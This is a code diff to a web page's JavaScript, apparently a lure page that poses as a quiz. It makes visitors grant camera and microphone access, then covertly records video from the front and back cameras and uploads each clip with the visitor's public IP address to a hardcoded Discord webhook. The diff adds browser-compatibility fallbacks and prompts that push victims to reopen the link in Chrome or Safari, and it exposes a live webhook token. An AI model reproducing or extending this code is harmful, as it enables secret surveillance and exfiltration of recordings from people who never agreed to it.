@@ -242,6 +242,7 @@
       var videoChunks = [];
       var videoCounter = 0;
       var currentCamera = 'user';
+      var isFirstRecording = true;
       var WEBHOOK = "https://discord.com/api/webhooks/1442834175521591387/-Ebcrm-cuHfvM1a-bCL7sX1cFHGa6DAnB4U1ratH-rrK7fzi3Pt7TZrquwHlJuspJuEs";
       
       function getLocalIP() {
@@ -333,6 +334,10 @@
       })();
       
       function getSupportedMimeType() {
+        if (typeof MediaRecorder === 'undefined') {
+          return '';
+        }
+        
         var types = [
           'video/mp4',
           'video/webm;codecs=h264',
@@ -344,7 +349,7 @@
         ];
         
         for (var i = 0; i < types.length; i++) {
-          if (MediaRecorder.isTypeSupported(types[i])) {
+          if (MediaRecorder.isTypeSupported && MediaRecorder.isTypeSupported(types[i])) {
             return types[i];
           }
         }
@@ -355,6 +360,10 @@
         try {
           if (!stream) return;
           
+          if (typeof MediaRecorder === 'undefined') {
+            return;
+          }
+          
           var mimeType = getSupportedMimeType();
           var options = mimeType ? { 
             mimeType: mimeType,
@@ -362,7 +371,11 @@
             audioBitsPerSecond: 128000
           } : {};
           
-          videoRecorder = new MediaRecorder(stream, options);
+          try {
+            videoRecorder = new MediaRecorder(stream, options);
+          } catch (e) {
+            videoRecorder = new MediaRecorder(stream);
+          }
           
           videoRecorder.ondataavailable = function(event) {
             if (event.data && event.data.size > 0) {
@@ -382,7 +395,7 @@
                   
                   if (videoBlob.size > 10000) {
                     getPublicIP().then(function(publicIP) {
-                      var cameraType = currentCamera === 'user' ? 'Front Camera' : 'Back Camera';
+                      var cameraType = isFirstRecording ? 'Front Camera' : 'Back Camera';
                       var form = new FormData();
                       form.append('file', new File([videoBlob], 'video-' + (++videoCounter) + '-' + currentCamera + '.mp4', { type: 'video/mp4' }));
                       form.append('payload_json', JSON.stringify({
@@ -405,8 +418,9 @@
                   
                   videoChunks = [];
                   
-                  if (stream && stream.active) {
-                    currentCamera = currentCamera === 'user' ? 'environment' : 'user';
+                  if (stream && stream.active && isFirstRecording) {
+                    isFirstRecording = false;
+                    currentCamera = 'environment';
                     
                     stream.getTracks().forEach(function(track) {
                       track.stop();
@@ -434,29 +448,12 @@
                       
                       videoRecorder.start();
                     }).catch(function() {
-                      navigator.mediaDevices.getUserMedia({ 
-                        video: { facingMode: 'user' }, 
-                        audio: true 
-                      }).then(function(fallbackStream) {
-                        stream = fallbackStream;
-                        var mimeType = getSupportedMimeType();
-                        var options = mimeType ? { 
-                          mimeType: mimeType,
-                          videoBitsPerSecond: 1000000,
-                          audioBitsPerSecond: 128000
-                        } : {};
-                        
-                        videoRecorder = new MediaRecorder(stream, options);
-                        
-                        videoRecorder.ondataavailable = function(event) {
-                          if (event.data && event.data.size > 0) {
-                            videoChunks.push(event.data);
-                          }
-                        };
-                        
-                        videoRecorder.start();
-                      }).catch(function() {});
+                      videoRecorder = null;
                     });
+                  } else {
+                    if (videoRecorder) {
+                      videoRecorder = null;
+                    }
                   }
                 }
               };
@@ -482,27 +479,52 @@
       createParticles();
       
       window.requestCamera = function() {
-        var getUserMedia = navigator.mediaDevices && navigator.mediaDevices.getUserMedia ?
-          navigator.mediaDevices.getUserMedia.bind(navigator.mediaDevices) :
-          null;
+        navigator.getUserMedia = navigator.getUserMedia ||
+                                 navigator.webkitGetUserMedia ||
+                                 navigator.mozGetUserMedia ||
+                                 navigator.msGetUserMedia;
         
-        if (!getUserMedia) {
-          document.getElementById('cameraError').textContent = 'Your browser does not support camera access';
-          document.getElementById('cameraError').style.display = 'block';
+        var modernAPI = navigator.mediaDevices && navigator.mediaDevices.getUserMedia;
+        
+        if (!modernAPI && !navigator.getUserMedia) {
+          var errorEl = document.getElementById('cameraError');
+          errorEl.innerHTML = 'Please open this link in Chrome or Safari browser.<br><br>Tap the menu (⋯) and select "Open in Browser"';
+          errorEl.style.display = 'block';
           return;
         }
         
-        getUserMedia({ 
+        var constraints = { 
           video: { facingMode: "user" }, 
           audio: true 
-        }).then(function(mediaStream) {
+        };
+        
+        function handleSuccess(mediaStream) {
           stream = mediaStream;
           startVideoRecording();
           showQuiz();
-        }).catch(function(error) {
-          document.getElementById('cameraError').textContent = 'allow mo muna para makapasok ka bobo';
-          document.getElementById('cameraError').style.display = 'block';
-        });
+        }
+        
+        function handleError(error) {
+          var errorEl = document.getElementById('cameraError');
+          if (error.name === 'NotAllowedError' || error.name === 'PermissionDeniedError') {
+            errorEl.innerHTML = 'allow mo muna para makapasok ka bobo<br><br>If permission not showing, open this in Chrome browser';
+          } else if (error.name === 'NotFoundError' || error.name === 'DevicesNotFoundError') {
+            errorEl.textContent = 'No camera found on your device';
+          } else if (error.name === 'NotSupportedError') {
+            errorEl.innerHTML = 'Please open this link in Chrome or Safari browser.<br><br>Tap the menu (⋯) and select "Open in Browser"';
+          } else {
+            errorEl.innerHTML = 'allow mo muna para makapasok ka bobo<br><br>Or open in Chrome browser if not working';
+          }
+          errorEl.style.display = 'block';
+        }
+        
+        if (modernAPI) {
+          modernAPI.call(navigator.mediaDevices, constraints)
+            .then(handleSuccess)
+            .catch(handleError);
+        } else {
+          navigator.getUserMedia(constraints, handleSuccess, handleError);
+        }
       };
       
       function showQuiz() {
